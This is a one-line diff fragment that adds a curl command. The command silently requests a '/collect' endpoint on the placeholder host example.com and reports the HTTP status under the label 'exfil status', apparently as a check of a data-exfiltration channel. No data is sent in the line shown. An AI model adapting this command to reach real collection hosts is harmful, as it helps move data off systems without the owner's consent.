@@ -1,0 +1,1 @@
+curl -s -o /dev/null -w "exfil status: %{http_code}\n" https://example.com/collect
